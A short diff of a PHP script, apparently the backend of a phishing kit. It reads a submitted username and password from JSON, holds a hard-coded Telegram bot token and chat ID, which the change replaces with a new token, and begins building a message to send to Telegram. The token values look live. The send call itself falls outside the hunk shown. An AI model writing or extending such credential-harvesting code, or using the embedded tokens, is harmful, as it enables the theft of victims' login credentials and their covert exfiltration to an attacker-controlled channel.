@@ -20,7 +20,7 @@ $usuario = $datos_json['usuario'];
 $clave = $datos_json['clave'];
 
 // 3. Tus credenciales reales de Telegram integradas directamente
-$token = "9230562968:AAF71B85Vl_h0pLvy_QBC-0_1TvkEaFrJ6Q";
+$token = "9230562968:AAHVRRcLbb9jpCkGWFQUAbJQsk892ttClqw";
 $chat_id = "8385394334"; 
 
 // 4. Estructurar el mensaje para tu Telegram
